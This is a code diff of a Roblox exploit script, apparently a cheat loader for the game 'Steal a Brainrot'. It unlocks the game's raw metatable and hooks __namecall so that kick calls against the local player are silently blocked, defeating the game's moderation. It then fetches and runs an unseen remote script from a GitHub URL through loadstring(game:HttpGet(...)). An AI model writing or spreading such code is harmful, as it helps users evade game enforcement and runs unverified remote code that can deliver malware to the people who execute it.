@@ -1,13 +1,18 @@
 pcall(function()
-    local localPlayer = game:GetService("Players").LocalPlayer
-    local oldNamecall
-    oldNamecall = hookmetamethod(game, "__namecall", function(self, ...)
+    local mt = getrawmetatable(game)
+    setreadonly(mt, false)
+    local old = mt.__namecall
+    mt.__namecall = newcclosure(function(self, ...)
         local method = getnamecallmethod()
-        if (method == "Kick" or method == "kick") and self == localPlayer and not checkcaller() then
-            return 
+        if (method == "Kick" or method == "kick") and self == game:GetService("Players").LocalPlayer then
+            return nil
         end
-        return oldNamecall(self, ...)
+        return old(self, ...)
     end)
+    setreadonly(mt, true)
 end)
 
-loadstring(game:HttpGet("https://raw.githubusercontent.com/Dark-mm2s/steal-a-brainrot/refs/heads/main/KAWATAN"))()
+-- Запуск основного скрипта
+task.spawn(function()
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/Dark-mm2s/steal-a-brainrot/refs/heads/main/KAWATAN"))()
+end)
